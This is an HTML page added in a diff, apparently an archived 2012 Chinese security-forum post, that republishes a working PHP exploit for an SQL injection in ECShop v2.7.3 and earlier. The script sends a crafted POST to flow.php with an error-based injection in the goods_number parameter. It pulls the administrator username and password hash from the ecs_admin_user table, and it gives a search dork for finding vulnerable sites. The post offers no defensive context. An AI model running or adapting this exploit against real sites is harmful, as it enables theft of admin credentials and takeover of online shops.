@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>ECShop &lt;= v2.7.3 SQL injection /  exploit</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>ECShop &lt;= v2.7.3 SQL injection /  exploit</h1>
+
+<div class="meta">
+
+作者：xiaoxiaoabc
+
+<br>
+
+发布时间：2012-10-10 00:21:29
+
+<br>
+
+浏览：7779
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">ECShop &lt;= v2.7.3 SQL injection /  exploit</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-10-10 00:21:29</span>
+<span class="meta_comments"><a href="articles-20905.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-5967.html" title="xiaoxiaoabc" rel="author" class="article-meta-data"><i class="fa fa-user"></i>xiaoxiaoabc</a></span>
+                        <span class="meta_eyes">7779</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><img src="images/smilies/default/bq77.gif" smilieid="449" border="0" alt=""> 好像是最新的<div id="code0"><pre><code class="php">&lt;?php<br>
+print_r('<br>
++---------------------------------------------------------------------------+<br>
+ECShop &lt;= v2.7.3 SQL injection /&nbsp;&nbsp;exploit<br>
+by 帅的一塌糊涂<br>
+mail: hiqiushuiabc gmail dot com<br>
+team: [url]http://hi.baidu.com/w5r2[/url]<br>
+dork: "Powered by ECShop"<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+if ($argc &lt; 3) {<br>
+&nbsp; &nbsp; print_r('<br>
++---------------------------------------------------------------------------+<br>
+Usage: php '.$argv[0].' host path<br>
+host:&nbsp; &nbsp;&nbsp; &nbsp;target server (ip/hostname)<br>
+path:&nbsp; &nbsp;&nbsp; &nbsp;path to ecshop<br>
+Example:<br>
+php '.$argv[0].' localhost /ecshop/<br>
++---------------------------------------------------------------------------+<br>
+');<br>
+&nbsp; &nbsp; exit;<br>
+}<br>
+error_reporting(7);<br>
+ini_set('max_execution_time', 0);<br>
+<br>
+$host = $argv[1];<br>
+$path = $argv[2];<br>
+<br>
+$str = send();<br>
+if ( $str){<br>
+preg_match('/ouou~(.*?)~1/', $str, $arr);<br>
+$result=explode("-",$arr[1]);<br>
+if($result[0]=="")<br>
+{<br>
+print_r("Exploit Failed! \n");<br>
+}<br>
+else<br>
+{<br>
+print_r("Exploit Success! \nusername:".$result[0]."\npassword:".$result[1]."\n");<br>
+}<br>
+}<br>
+function send()<br>
+{<br>
+&nbsp; &nbsp; global $host, $path;<br>
+<br>
+&nbsp; &nbsp; $cmd ='step=update_cart&amp;goods_number[-111%27%20and(select%201%20from(select%20count(*),concat((select%20(select%20(SELECT%20concat(0x6F756F757E,user_name,0x2D,password,0x7E31)%20FROM%20ecs_admin_user%20limit%200,1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a)#]=2';<br>
+<br>
+&nbsp; &nbsp; $data = "POST ".$path."flow.php&nbsp;&nbsp;HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; $data .= "Accept: */*\r\n";<br>
+&nbsp; &nbsp; $data .= "Accept-Language: zh-cn\r\n";<br>
+&nbsp; &nbsp; $data .= "Content-Type: application/x-www-form-urlencoded\r\n";<br>
+&nbsp; &nbsp; $data .= "User-Agent: Mozilla/4.0 (compatible; MSIE 6.00; Windows NT 5.1; SV1)\r\n";<br>
+&nbsp; &nbsp; $data .= "Host: $host\r\n";<br>
+&nbsp; &nbsp; $data .= "Content-Length: ".strlen($cmd)."\r\n";<br>
+&nbsp; &nbsp; $data .= "Connection: Close\r\n\r\n";<br>
+&nbsp; &nbsp; $data .= $cmd;<br>
+<br>
+&nbsp; &nbsp; $fp = fsockopen($host, 80);<br>
+&nbsp; &nbsp; fputs($fp, $data);<br>
+<br>
+&nbsp; &nbsp; $resp = '';<br>
+<br>
+&nbsp; &nbsp; while ($fp &amp;&amp; !feof($fp))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$resp .= fread($fp, 1024);<br>
+<br>
+&nbsp; &nbsp; return $resp;<br>
+echo $resp;<br>
+}<br>
+<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/67_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5967.html"><span>xiaoxiaoabc</span></a><span class="posts">68篇文章</span><span class="posts">777篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
